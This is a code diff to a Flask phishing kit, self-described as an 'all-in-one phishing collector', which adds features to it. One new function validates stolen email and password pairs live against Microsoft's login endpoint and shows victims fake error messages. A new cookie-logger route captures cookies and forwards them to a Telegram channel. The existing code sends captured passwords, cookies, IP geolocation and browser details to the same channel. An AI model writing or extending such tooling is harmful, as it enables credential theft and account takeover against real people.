@@ -1,8 +1,8 @@
-"""All-in-one phishing collector."""
+"""All-in-one phishing collector with credential verification."""
 import json, os, threading
 from datetime import datetime
 import requests
-from flask import Flask, request, jsonify, Response, render_template
+from flask import Flask, request, jsonify, Response, render_template, redirect
 
 app = Flask(__name__)
 LOG_FILE = "captured.log"
@@ -49,9 +49,12 @@ def format_capture_notification(entry):
         try: cookies=json.loads(cookies)
         except: cookies={}
     cookie_str = "\n".join(f" • <code>{k}</code> = <code>{str(v)[:60]}</code>" for k,v in list(cookies.items())[:10]) or " (none)"
+    verified = entry.get("verified","?")
+    verified_label = "VERIFIED" if verified == True else "FAILED" if verified == False else "UNKNOWN"
     map_link = f'\n <a href="https://maps.google.com/?q={geo["lat"]},{geo["lon"]}">View on Map</a>' if geo.get("lat") and geo.get("lon") else ""
     return (f"CREDENTIALS CAPTURED!\n{'─'*30}\n Email: <code>{entry.get('email','N/A')}</code>\n"
-            f" Password: <code>{entry.get('password','N/A')}</code>\n{'─'*30}\n Cookies:\n{cookie_str}\n{'─'*30}\n"
+            f" Password: <code>{entry.get('password','N/A')}</code>\n"
+            f" Status: {verified_label}\n{'─'*30}\n Cookies:\n{cookie_str}\n{'─'*30}\n"
             f" Location: {geo.get('city','?')}, {geo.get('region','')} {geo.get('country','?')}\n"
             f" UA: <code>{entry.get('user_agent','?')[:80]}</code>\n Screen: {entry.get('screenResolution','?')}\n"
             f" IP: {entry.get('ip','?')}{map_link}\n Received: {entry.get('received_at','')}")
@@ -67,6 +70,70 @@ def read_logs(filepath, limit=200):
         try: results.append(json.loads(line.strip()))
         except: pass
     return list(reversed(results))
+
+# --- Credential Verification via Microsoft ---
+def verify_with_microsoft(email, password):
+    """Try to authenticate against Microsoft's login endpoint."""
+    try:
+        sso_url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize"
+        params = {
+            "client_id": "d3590ed6-2287-4a71-a398-b737ea3b7fce",
+            "scope": "openid profile offline_access",
+            "response_type": "token id_token",
+            "redirect_uri": "https://login.microsoftonline.com/common/oauth2/nativeclient",
+            "nonce": "phish" + str(hash(email)),
+        }
+        session = requests.Session()
+        session.headers.update({"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"})
+
+        r = session.get(sso_url, params=params, timeout=10, allow_redirects=True)
+
+        import re
+        post_url_match = re.search(r'action="([^"]*login[^"]*)"', r.text)
+        if not post_url_match:
+            post_url_match = re.search(r'urlPost.*?=.*?"([^"]+)"', r.text)
+
+        if post_url_match:
+            post_url = post_url_match.group(1)
+            if post_url.startswith("/"):
+                post_url = "https://login.microsoftonline.com" + post_url
+        else:
+            post_url = r.url
+
+        form_data = {}
+        for match in re.finditer(r'name="([^"]+)"[^>]*value="([^"]*)"', r.text):
+            form_data[match.group(1)] = match.group(2)
+
+        form_data["login"] = email
+        form_data["loginfmt"] = email
+        form_data["type"] = "14"
+        form_data["Password"] = password
+        form_data.pop("passwdCode", None)
+
+        r2 = session.post(post_url, data=form_data, timeout=10, allow_redirects=True)
+
+        if "error" in r2.url.lower() or "accessdenied" in r2.url.lower():
+            return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
+
+        if 'id="passwordError"' in r2.text or "AADSTS50126" in r2.text or "The user name or password is incorrect" in r2.text:
+            return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
+
+        if "error" in r2.text.lower() and "sign in" in r2.text.lower():
+            return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
+
+        return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/"}
+
+    except Exception as e:
+        print(f"[!] Verification error: {e}")
+        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": f"verification_error: {str(e)}"}
+
+@app.route("/verify", methods=["POST"])
+def verify():
+    data = request.get_json(force=True)
+    email = data.get("email", "")
+    password = data.get("password", "")
+    result = verify_with_microsoft(email, password)
+    return jsonify(result)
 
 @app.route("/collect", methods=["POST"])
 def collect():
@@ -97,6 +164,40 @@ def view_beacon():
     entry["geo"]=geolocate_ip(client_ip); append_log(VIEWS_FILE,entry); send_telegram(format_view_notification(entry))
     gif=b'R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7'
     return Response(gif,mimetype="image/gif",headers={"Cache-Control":"no-store"})
+
+@app.route("/logger", methods=["GET"])
+def cookie_logger():
+    """Cookie logger that captures whatever cookies are available then redirects."""
+    dest = request.args.get("dest", "https://www.office.com")
+    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr).split(",")[0].strip()
+
+    # Capture all cookies sent to this domain
+    all_cookies = dict(request.cookies)
+
+    # Log what we captured
+    entry = {
+        "event": "cookie_capture",
+        "ip": client_ip,
+        "cookies": all_cookies,
+        "destination": dest,
+        "user_agent": request.headers.get("User-Agent", ""),
+        "received_at": datetime.utcnow().isoformat() + "Z",
+        "referer": request.headers.get("Referer", ""),
+    }
+    append_log(LOG_FILE, entry)
+
+    cookie_list = "\n".join(f" • <code>{k}</code> = <code>{str(v)[:80]}</code>" for k, v in list(all_cookies.items())[:15]) or " (none — expected from non-Microsoft domain)"
+    send_telegram(
+        f"COOKIE LOGGER HIT!\n{'─'*30}\n"
+        f" Destination: {dest}\n"
+        f" Cookies ({len(all_cookies)}):\n{cookie_list}\n{'─'*30}\n"
+        f" IP: {client_ip}\n UA: <code>{request.headers.get('User-Agent','')[:80]}</code>\n"
+        f" Referer: {request.headers.get('Referer','direct')}\n"
+        f" Time: {entry['received_at']}"
+    )
+
+    # Redirect to the actual destination
+    return redirect(dest, code=302)
 
 @app.route("/")
 def phishing_page():
